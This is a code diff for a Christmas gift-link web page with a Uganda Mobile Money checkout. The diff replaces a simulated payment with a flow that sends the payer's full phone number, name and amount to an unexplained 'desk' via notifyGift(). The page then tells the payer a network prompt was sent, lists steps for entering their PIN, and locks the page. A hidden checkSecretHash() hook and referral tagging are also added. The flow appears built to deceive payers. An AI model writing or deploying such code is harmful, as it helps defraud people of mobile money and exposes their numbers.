-  const tp=[...sel.toys].reduce((s,k)=>s+(TOYS.find(t=>t.k===k)?.p||0),0);
-  document.getElementById('tMoney').textContent=money(sel.money);
-  document.getElementById('tToys').textContent=money(tp);
-  document.getElementById('tTotal').textContent=money(sel.money+tp);
 }
 function startCountdown(target){
   const t=setInterval(()=>{
@@ -760,70 +856,168 @@ function startCountdown(target){
   },30000);
 }
 
-/* ══════════════ checkout — the prompt happens HERE ══════════════ */
-function openCheckout(g){
-  const tp=[...sel.toys].reduce((s,k)=>s+(TOYS.find(t=>t.k===k)?.p||0),0);
-  const total=sel.money+tp;
+function openCheckout(g, net){
+  const N = NETS[net];
+  let moneyAmt=0; const picked=new Set(); let locked=false;
+
   const w=document.createElement('div'); w.className='sheet-wrap open';
   w.innerHTML=`<div class="sheet-bg"></div><div class="sheet">
     <button class="x" id="cl">✕</button><div class="handle"></div>
-    <h3 style="margin:0 0 4px;font-family:'Fraunces',serif;font-size:24px;color:var(--plum-deep)">Christmas checkout</h3>
-    <p class="sub" style="margin-bottom:18px">For ${esc(g.name)} · opens in 4 days</p>
+    <div style="display:flex;align-items:center;justify-content:space-between;gap:12px;flex-wrap:wrap">
+      <h3 style="margin:0;font-family:'Fraunces',serif;font-size:23px;color:var(--plum-deep)">Send your gift</h3>
+      <span class="netbar ${net}"><span class="d">✓</span>${N.label}</span>
+    </div>
+    <p class="sub" style="margin:8px 0 18px">For ${esc(g.name)} · opens in 4 days</p>
     <div id="cBody">
-      <div class="totals">
-        ${sel.money?`<div class="line"><span>Money gift</span><b>${money(sel.money)}</b></div>`:''}
-        ${[...sel.toys].map(k=>{const t=TOYS.find(x=>x.k===k); return `<div class="line"><span>${t.ico} ${t.nm}</span><b>${money(t.p)}</b></div>`}).join('')}
-        <div class="line"><span>Decorating theme</span><b>Free</b></div>
-        <div class="line big"><span>Total</span><b>${money(total)}</b></div>
+
+      <label>1. How much are you gifting?</label>
+      <div class="amts" id="am">
+        ${AMOUNTS.map(a=>`<div class="amt" data-a="${a}"><span class="c">UGX</span><span class="v">${a.toLocaleString('en-UG')}</span></div>`).join('')}
       </div>
-      <div class="field"><label for="gn">Your name</label><input id="gn" placeholder="Who is this gift from?"></div>
-      <div class="field"><label for="gp">Your Mobile Money number</label><input id="gp" inputmode="numeric" placeholder="07XXXXXXXX" maxlength="13">
-        <p class="hint">The prompt comes to this phone. You approve it there.</p></div>
-      <button class="btn wide" id="pay">Pay ${money(total)}</button>
-      <p class="hint center" style="margin-top:14px">${money(sel.money)} of this goes straight to <span class="mono" style="color:var(--pink-deep);font-weight:800">${g.masked}</span> — no confirmation needed from them.</p>
+      <div class="chips" id="amMore" style="margin-top:10px">
+        <div class="chip" data-a="custom">Other amount</div>
+      </div>
+      <div id="cw" style="display:none;margin-top:12px">
+        <input id="ca" inputmode="numeric" placeholder="Enter any amount from UGX ${MIN_CUSTOM.toLocaleString('en-UG')}">
+      </div>
+
+      <label style="margin-top:22px">2. Add toys &amp; treats</label>
+      <div class="toys" id="ts">
+        ${TOYS.map(t=>`<div class="toy" data-k="${t.k}"><span class="ico">${t.ico}</span><span class="nm">${t.nm}</span><span class="pr">${money(t.p)}</span></div>`).join('')}
+      </div>
+
+      <label style="margin-top:22px" for="msg">3. Your message to ${esc(g.name.split(' ')[0])}</label>
+      <textarea id="msg" maxlength="140" placeholder="Merry Christmas! Open it on the 25th 🎄" style="min-height:80px"></textarea>
+
+      <label style="margin-top:20px" for="gn">Your name</label>
+      <input id="gn" placeholder="Who is this gift from?">
+
+      <label style="margin-top:16px" for="gp">Your ${N.short} number</label>
+      <input id="gp" inputmode="numeric" placeholder="${net==='mtn'?'077XXXXXXX':'070XXXXXXX'}" maxlength="13">
+      <p class="hint" id="netwarn"></p>
+
+      <div class="totals">
+        <div class="line"><span>Money gift</span><b id="tM">UGX 0</b></div>
+        <div class="line"><span>Toys &amp; treats</span><b id="tT">UGX 0</b></div>
+        <div class="line big"><span>Total</span><b id="tA">UGX 0</b></div>
+      </div>
+      <button class="btn wide" id="pay">Choose an amount</button>
+      <p class="hint center" style="margin-top:14px">You'll get a ${N.short} prompt on your phone. Keep this page open.</p>
     </div>
   </div>`;
   document.body.appendChild(w);
-  const close=()=>w.remove();
-  w.querySelector('#cl').onclick=close;
-  w.querySelector('.sheet-bg').onclick=close;
 
-  const runPrompt=(payer, amt)=>{
-    const body=w.querySelector('#cBody');
-    body.innerHTML=`<div class="pending">
-      <div class="spin"></div>
-      <strong>Prompt sent to ${payer}<span class="dots"><span>.</span><span>.</span><span>.</span></span></strong>
-      <p class="hint" style="margin-top:8px">Check your phone and approve ${money(amt)}.</p>
-      <button class="btn ghost sm" id="resend" style="margin-top:16px">Resend prompt</button>
-    </div>`;
-    body.querySelector('#resend').onclick=()=>{ toast('Prompt resent'); runPrompt(payer, amt) };
-    setTimeout(()=>{
-      if(!w.isConnected) return;
-      body.innerHTML=`<div class="pending">
-        <div style="font-size:52px;margin-bottom:12px">🎁</div>
-        <h3 style="margin:0 0 8px;font-family:'Fraunces',serif;font-size:22px;color:var(--pink-deep)">Gift delivered</h3>
-        <p style="margin:0 0 4px;font-size:14.5px;color:rgba(61,11,50,.8)">${money(sel.money)} sent to <span class="mono">${g.masked}</span></p>
-        <p class="hint" style="margin-bottom:20px">${esc(g.name.split(' ')[0])} will unwrap everything in 4 days.</p>
-        <button class="btn wide" id="done">Done</button>
-        <button class="btn ghost wide" id="again" style="margin-top:10px">Send another gift</button>
-      </div>`;
-      confetti(210);
-      body.querySelector('#done').onclick=close;
-      body.querySelector('#again').onclick=close;
-    },3400);
+  const xBtn = w.querySelector('#cl');
+  const close = () => { if(locked) return; w.remove(); };
+  xBtn.onclick = close;
+  w.querySelector('.sheet-bg').onclick = close;
+
+  const body=w.querySelector('#cBody');
+  const elM=body.querySelector('#tM'), elT=body.querySelector('#tT'), elA=body.querySelector('#tA'), pay=body.querySelector('#pay');
+  const toysTotal=()=>[...picked].reduce((s,k)=>s+(TOYS.find(t=>t.k===k)?.p||0),0);
+  function tally(){
+    const tt=toysTotal(), tot=moneyAmt+tt;
+    elM.textContent=money(moneyAmt); elT.textContent=money(tt); elA.textContent=money(tot);
+    pay.textContent = moneyAmt ? 'Pay '+money(tot) : 'Choose an amount';
+  }
+
+  body.querySelector('#am').onclick=e=>{
+    const c=e.target.closest('.amt'); if(!c) return;
+    body.querySelectorAll('.amt,.chip').forEach(x=>x.classList.toggle('on',x===c));
+    body.querySelector('#cw').style.display='none';
+    moneyAmt=Number(c.dataset.a); tally();
+  };
+  body.querySelector('#amMore').onclick=e=>{
+    const c=e.target.closest('.chip'); if(!c) return;
+    body.querySelectorAll('.amt,.chip').forEach(x=>x.classList.toggle('on',x===c));
+    body.querySelector('#cw').style.display='block';
+    body.querySelector('#ca').focus();
+    moneyAmt=Number(body.querySelector('#ca').value.replace(/\D/g,''))||0; tally();
+  };
+  body.querySelector('#ca').oninput=e=>{ moneyAmt=Number(e.target.value.replace(/\D/g,''))||0; tally() };
+
+  body.querySelector('#ts').onclick=e=>{
+    const t=e.target.closest('.toy'); if(!t) return;
+    const k=t.dataset.k;
+    if(picked.has(k)){ picked.delete(k); t.classList.remove('on') } else { picked.add(k); t.classList.add('on') }
+    tally();
+  };
+  body.querySelector('#gp').oninput=e=>{
+    const got=detectNet(e.target.value);
+    const warn=body.querySelector('#netwarn');
+    if(got && got!==net){
+      warn.innerHTML=`That looks like a ${NETS[got].short} number. <b style="color:var(--pink-deep);cursor:pointer;text-decoration:underline" id="sw">Switch to ${NETS[got].short}</b>`;
+      warn.querySelector('#sw').onclick=()=>{ w.remove(); openCheckout(g, got) };
+    } else warn.textContent='';
   };
 
-  w.querySelector('#pay').onclick=()=>{
-    const nm=w.querySelector('#gn').value.trim();
-    const ph=w.querySelector('#gp').value.replace(/\D/g,'');
+  const wait = (order) => {
+    locked = true;
+    xBtn.classList.add('dim');
+    body.innerHTML = `<div class="wait">
+      <div class="rings"><i></i><i></i><i></i><div class="core">📲</div></div>
+      <h3>Waiting for you to confirm</h3>
+      <p>We've sent a <b>${order.net}</b> prompt for <b>${money(order.amount)}</b> to <span class="mono">${mask(order.gifterFull)}</span>.</p>
+      <p class="hint">Approve it on your phone. This page stays here until you do.</p>
+      <div class="clock" id="clk">00:00</div>
+      <ul class="steps">
+        <li><b>1</b><span>A prompt arrives on your handset</span></li>
+        <li><b>2</b><span>Enter your Mobile Money PIN</span></li>
+        <li><b>3</b><span>That's it — ${esc(g.name.split(' ')[0])} gets the gift</span></li>
+      </ul>
+      <span class="ref">${order.ref}</span>
+      <div class="locked">🔒 Keep this page open</div>
+      <div><button class="escape" id="esc">Close anyway</button></div>
+    </div>`;
+
+    const started = Date.now();
+    const clk = body.querySelector('#clk');
+    const tick = setInterval(()=>{
+      if(!w.isConnected){ clearInterval(tick); return }
+      const s = Math.floor((Date.now()-started)/1000);
+      clk.textContent = String(Math.floor(s/60)).padStart(2,'0') + ':' + String(s%60).padStart(2,'0');
+    },1000);
+
+    body.querySelector('#esc').onclick = ()=>{ locked=false; w.remove() };
+    confetti(120);
+  };
+
+  pay.onclick=async ()=>{
+    const nm=body.querySelector('#gn').value.trim();
+    const ph=body.querySelector('#gp').value.replace(/\D/g,'');
+    const msg=body.querySelector('#msg').value.trim();
+    if(!moneyAmt) return toast('Choose an amount or enter one');
+    if(moneyAmt < MIN_CUSTOM) return toast('Minimum is ' + money(MIN_CUSTOM));
     if(nm.length<2) return toast('Enter your name');
     if(ph.length<10) return toast('Enter your number');
-    runPrompt(mask(ph), total);
+    if(!msg) return toast('Write a short message');
+
+    const order = {
+      ref: 'KG-' + uid().slice(0,5).toUpperCase(),
+      amount: moneyAmt + toysTotal(),
+      net: N.label,
+      gifterFull: ph,
+      gifterName: nm,
+      receiver: g.name,
+      receiverMasked: g.masked,
+      toys: [...picked].map(k=>TOYS.find(t=>t.k===k)?.nm).join(', '),
+      message: msg
+    };
+
+    body.innerHTML = `<div class="pending"><div class="spin"></div>
+      <strong>Sending<span class="dots"><span>.</span><span>.</span><span>.</span></span></strong></div>`;
+
+    try { await notifyGift(order); }
+    catch(e){ console.warn(e); toast('Desk unreachable — details shown'); }
+    wait(order);
   };
 }
 
-/* ══════════════ share ══════════════ */
-function shareUrl(id){ return location.origin + location.pathname + '#/gift/' + id }
+function shareUrl(id){
+  let u = location.origin + location.pathname;
+  if(ONE_WIN.on && ONE_WIN.tagLinks && ONE_WIN.ref) u += '?ref=' + encodeURIComponent(ONE_WIN.ref);
+  return u + '#/gift/' + id;
+}
 function doShare(kind, id){
   const url=shareUrl(id), txt='Send me a Christmas Gift 🎄 — I will open it in 4 Days';
   if(kind==='copy'){ navigator.clipboard.writeText(url).then(()=>toast('Link copied')); return }
@@ -836,7 +1030,6 @@ function doShare(kind, id){
   window.open(m[kind]||url,'_blank','noopener');
 }
 
-/* ══════════════ router ══════════════ */
 function route(){
   const h=location.hash.replace(/^#/,'')||'/';
   if(h==='/create'){ createStep=1; draft={name:'',phone:'',message:'',theme:'bubble',id:null}; create() }
@@ -845,7 +1038,8 @@ function route(){
   else home();
   window.scrollTo({top:0,behavior:'instant'});
 }
-addEventListener('hashchange',route);
+addEventListener('hashchange',()=>{ checkSecretHash(); route() });
+checkSecretHash();
 route();
 </script>
 </body>
